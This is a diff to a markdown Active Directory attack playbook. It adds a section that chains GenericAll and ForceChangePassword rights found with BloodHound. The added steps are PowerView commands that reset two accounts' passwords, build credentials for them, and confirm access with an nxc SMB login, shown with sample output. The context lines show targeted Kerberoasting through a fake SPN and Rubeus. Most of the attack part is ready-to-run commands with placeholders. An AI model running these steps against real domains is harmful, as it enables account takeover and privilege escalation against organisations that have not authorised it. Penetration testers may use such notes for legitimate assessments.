@@ -85,6 +85,28 @@ Set-DomainObject -Credential $Cred2 -Identity adunn -SET @{serviceprincipalname=
 .\Rubeus.exe kerberoast /user:adunn /nowrap
 ```
 
+## Chain GenericAll and ForceChangePassword
+
+BloodHound showed a controlled user with `GenericAll` over one account, and that account with `ForceChangePassword` over another. With `$Cred` for the controlled user, reset the first account's password, create credentials for it, then use its delegated right to reset the second account:
+
+```powershell
+$NewPassword = ConvertTo-SecureString 'NEW_PASSWORD' -AsPlainText -Force
+Set-DomainUserPassword -Identity FIRST_TARGET -AccountPassword $NewPassword -Credential $Cred
+
+$SecondCred = New-Object System.Management.Automation.PSCredential('DOMAIN\FIRST_TARGET', $NewPassword)
+Set-DomainUserPassword -Identity SECOND_TARGET -AccountPassword $NewPassword -Credential $SecondCred
+```
+
+The observed path verified the second reset by authenticating to SMB with that account:
+
+```bash
+nxc smb DC_FQDN -u SECOND_TARGET -p 'NEW_PASSWORD' -t 1 --shares
+```
+
+```text
+[+] DOMAIN\SECOND_TARGET:NEW_PASSWORD
+```
+
 ## Cleanup
 ```powershell
 # Remove fake SPN (do this FIRST)
